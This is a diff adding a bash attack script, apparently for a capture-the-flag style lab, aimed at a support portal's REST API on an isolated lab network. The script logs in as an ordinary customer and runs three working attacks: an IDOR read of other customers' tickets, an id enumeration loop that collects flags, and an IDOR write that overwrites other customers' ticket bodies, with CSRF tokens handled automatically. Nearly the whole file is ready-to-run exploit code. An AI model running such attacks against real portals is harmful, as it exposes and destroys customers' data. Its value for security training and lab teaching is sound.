@@ -1,0 +1,70 @@
+#!/usr/bin/env bash
+# G07 RAG lab - Kali web attacks against the Werkblick support portal REST API.
+# Run from the Kali attacker box on the isolated lab network (10.10.10.0/24).
+#
+#   Attack 4  Cross-customer data leak (IDOR read)     ./portal_attacks.sh read <ticket_id>
+#   Attack 5  Enumeration (id oracle)                  ./portal_attacks.sh enum [max_id]
+#   Attack 6  Overwrite / destruction (IDOR write)     ./portal_attacks.sh edit <ticket_id> "<new body>"
+#
+# You authenticate as an ORDINARY customer (e.g. alice) - the bugs let that
+# account reach other customers' tickets. Credentials come from the lab login
+# card / lab.env; export them before running:
+#
+#   export G07_USER=alice
+#   export G07_PASS='<alice password>'
+#   # optional, defaults shown:
+#   export G07_TARGET=http://10.10.10.10:8077
+#
+set -euo pipefail
+TARGET="${G07_TARGET:-http://10.10.10.10:8077}"
+: "${G07_USER:?export G07_USER (an ordinary customer login)}"
+: "${G07_PASS:?export G07_PASS}"
+JAR="$(mktemp)"; trap 'rm -f "$JAR"' EXIT
+
+jstr() { python3 -c 'import json,sys; print(json.dumps(sys.argv[1]))' "$1"; }
+
+meta_csrf() {   # read the CSRF token the portal renders into the page <meta>
+  curl -fsS -b "$JAR" -c "$JAR" "$1" | grep -oP '(?<=name="csrf" content=")[^"]+'
+}
+
+login() {   # establish a normal authenticated session
+  # 1. prime a session + CSRF token (every POST, login included, needs one)
+  local pre; pre="$(meta_csrf "$TARGET/support")"
+  # 2. authenticate with that token
+  curl -fsS -b "$JAR" -c "$JAR" -X POST "$TARGET/support/api/login" \
+       -H 'Content-Type: application/json' -H "X-CSRF-Token: $pre" \
+       --data "{\"name\":$(jstr "$G07_USER"),\"password\":$(jstr "$G07_PASS")}" >/dev/null \
+    || { echo "login failed - check G07_USER / G07_PASS / G07_TARGET" >&2; exit 1; }
+}
+
+csrf() { meta_csrf "$TARGET/support/dashboard"; }   # post-login token for writes
+
+case "${1:-}" in
+  read)                                   # ---- Attack 4: IDOR read ----
+    tid="${2:?usage: read <ticket_id>}"; login
+    echo "# GET /support/api/tickets/$tid  (object-level authz removed)"
+    curl -fsS -b "$JAR" "$TARGET/support/api/tickets/$tid" | python3 -m json.tool
+    ;;
+  enum)                                   # ---- Attack 5: enumeration ----
+    max="${2:-40}"; login
+    echo "# walking ticket ids 1..$max  (200 = exists, 404 = free)"
+    printf '%-4s %-5s %s\n' "id" "http" "flag (if any)"
+    for tid in $(seq 1 "$max"); do
+      code=$(curl -s -o /dev/null -w '%{http_code}' -b "$JAR" "$TARGET/support/api/tickets/$tid")
+      [ "$code" = 200 ] || continue
+      flag=$(curl -s -b "$JAR" "$TARGET/support/api/tickets/$tid" \
+             | grep -oE 'G07\{[^}]+\}' | head -1 || true)
+      printf '%-4s %-5s %s\n' "$tid" "$code" "${flag:-}"
+    done
+    ;;
+  edit)                                   # ---- Attack 6: IDOR write ----
+    tid="${2:?usage: edit <ticket_id> <body>}"; body="${3:?usage: edit <ticket_id> <body>}"
+    login; tok="$(csrf)"
+    echo "# POST /support/api/tickets/$tid/edit  (no ownership check)"
+    curl -fsS -b "$JAR" -X POST "$TARGET/support/api/tickets/$tid/edit" \
+         -H 'Content-Type: application/json' -H "X-CSRF-Token: $tok" \
+         --data "{\"body\":$(jstr "$body")}" | python3 -m json.tool
+    ;;
+  *)
+    echo "usage: $0 {read <id> | enum [max] | edit <id> <body>}" >&2; exit 2 ;;
+esac
